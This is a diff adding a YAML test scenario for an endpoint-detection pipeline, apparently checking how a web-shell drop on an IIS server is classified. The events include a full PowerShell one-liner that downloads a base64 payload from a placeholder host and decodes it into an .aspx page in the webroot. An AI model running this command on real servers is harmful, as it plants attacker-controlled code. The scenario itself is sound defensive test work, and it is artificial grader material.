@@ -1,0 +1,33 @@
+# Synthetic scenario (review 9, class 1: a file event is classified by its WRITER's command line). After a VERIFY,
+# one worker-lineage PowerShell process downloads a base64 file (DownloadFile) and writes it into a page with
+# FromBase64String: by the SPEC precedence the process is DOWNLOAD, and the page it writes is that same DOWNLOAD action
+# (not also DECODE / WRITE). Before the fix FortiEDR classified the page-create event from the (absent) Target command
+# line and raised DECODE as well (three "steps" from two actions). Must stay Medium.
+id: atk45_download_and_decode_same_writer_medium
+kind: attack
+title: whoami, then one PowerShell DownloadFile + FromBase64String into a page - VERIFY + DOWNLOAD, Medium, no AIA-SEQ
+provenance:
+  - 'review 9 (FortiEDR report): writer command line both DOWNLOAD and DECODE'
+seed: 4545
+domain: corp.example.org
+assets:
+  - {host: web45, ip: 192.0.2.145, site: app45.example.org, class: C, role: iis, os: WindowsServer2019}
+events:
+  - {t: 0, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami', ms_noise: false, step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: whoami}
+  - {t: 30, type: process_create, image: powershell.exe, parent_image: w3wp.exe, user: 'IIS APPPOOL\App45', cmdline: 'powershell.exe -nop -c "(New-Object Net.WebClient).DownloadFile(''https://files.example.net/p.b64'',''C:\Windows\Temp\p.b64''); [IO.File]::WriteAllBytes(''C:\inetpub\wwwroot\app\up45.aspx'',[Convert]::FromBase64String([IO.File]::ReadAllText(''C:\Windows\Temp\p.b64'')))"', ms_noise: false, step: DOWNLOAD}
+  - {dt: 0.8, type: file_create, image: powershell.exe, path: 'C:\Windows\Temp\p.b64', size: 2048}
+  - {dt: 0.2, type: file_create, image: powershell.exe, path: 'C:\inetpub\wwwroot\app\up45.aspx', size: 1536}
+expected:
+  aia:
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+  not_expected: [AIA-SEQ, AIA-03]
+  forbid_actions: [isolate, quarantine]
+  top_confidence: Medium
+  target_class: C
+  response:
+    A: 'auto-block IP, page; T0 prevention only'
+    B: 'auto-block IP, notify; T0 prevention only'
+    C: 'auto-block IP, notify; T0 prevention only'
+    D: 'block IP, notify; T0 prevention only'
+    E: 'notify; T0 prevention only'
